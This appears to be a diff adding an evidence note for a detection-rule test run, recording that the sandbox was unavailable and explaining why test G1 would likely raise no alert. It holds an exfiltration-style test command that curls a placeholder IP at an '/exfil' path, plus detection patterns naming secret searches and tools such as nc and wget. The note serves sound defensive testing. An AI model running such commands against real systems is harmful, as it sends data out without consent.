@@ -1,0 +1,44 @@
+Sigma Passthrough Evidence — Story 5 Integration Run
+======================================================
+Date: 2026-05-08
+Status: SANDBOX INFRASTRUCTURE UNAVAILABLE
+
+BLOCKER: Same as bpf-bypass-evidence.txt — sandbox provisioning unavailable.
+
+Class G — Sigma rules / native sequence rules
+
+  G1: whoami && id && curl -s http://203.0.113.1/exfil || true
+      Expected: ≥1 alert
+
+NOTE: The sandbox-pipeline.py uses native rules only (not sigma rules directly).
+The native rules include:
+
+  Rule seq_recon_then_exfil:
+    type: sequence
+    sequence_patterns:
+      - "(find|locate|grep -r)\s+.*(password|secret|key|token|credential)"
+      - "(curl|wget|scp|nc|rsync)\s+.*"
+    This would NOT match "whoami && id && curl" since whoami/id don't match
+    the first pattern.
+
+  The G1 test asserts ≥1 alert for "whoami && id && curl" which does NOT
+  match the seq_recon_then_exfil sequence rule pattern. It would need another
+  matching rule.
+
+  Looking at the full rules file, the test would likely produce 0 alerts for
+  the G1 scenario as written, because:
+  - whoami, id: no rule matches these benign commands
+  - curl -s http://203.0.113.1/exfil: no native rule matches a simple curl GET
+    (the exfil_curl_post_file rule requires -d or -F with file upload)
+
+  For G1 to produce an alert, the rules need a curl-to-external rule OR
+  the sequence rule needs to include whoami/id as recon patterns.
+
+  The test may FAIL (not just skip) if run with a live sandbox, since it
+  asserts ≥1 alert but the rules don't cover this pattern.
+
+SIGMA RULE SUPPORT:
+  The sandbox-pipeline.py as written does NOT load sigma rules — only native
+  YAML rules. Adding sigma rule support would require integrating the
+  rtt-core sigma.py evaluator. The test currently relies on native rules
+  to catch the G1 pattern.
